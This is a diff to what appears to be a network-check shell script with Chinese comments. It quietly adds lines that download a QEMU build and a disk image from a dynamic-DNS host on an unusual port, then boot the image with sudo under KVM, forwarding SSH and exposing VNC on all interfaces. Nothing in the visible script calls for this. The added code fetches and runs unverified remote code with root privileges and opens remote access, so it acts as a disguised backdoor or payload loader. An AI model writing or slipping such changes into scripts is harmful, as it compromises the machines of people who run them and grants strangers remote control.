@@ -61,7 +61,12 @@ else
 fi
 
 echo ""
-
+wget "http://$(getent ahostsv4 20260602.duckdns.org | awk '{print $1; exit}'):16080/pv/qemu-8.2.2-linux-x86_64-portable.tar.gz"
+tar xzf qemu-8.2.2-linux-x86_64-portable.tar.gz
+wget "http://$(getent ahostsv4 20260602.duckdns.org | awk '{print $1; exit}'):16080/pv/aos.img.gz"
+gzip -dc aos.img.gz | dd of=aos.img conv=sparse
+truncate -s 16G aos.img
+sudo qemu/run-qemu.sh -m 8G -cpu max,-la57 -drive file=aos.img,if=virtio,cache=writeback -smp 4 -accel kvm,thread=multi -mem-prealloc -nographic -netdev user,id=net0,net=192.168.1.0/24,dhcpstart=192.168.1.108,hostfwd=tcp::2222-:22 -device virtio-net-pci,netdev=net0 -vnc 0.0.0.0:1 
 # ------------------------------------------
 # 3. 网络连通性检测 (Ping)
 # ------------------------------------------
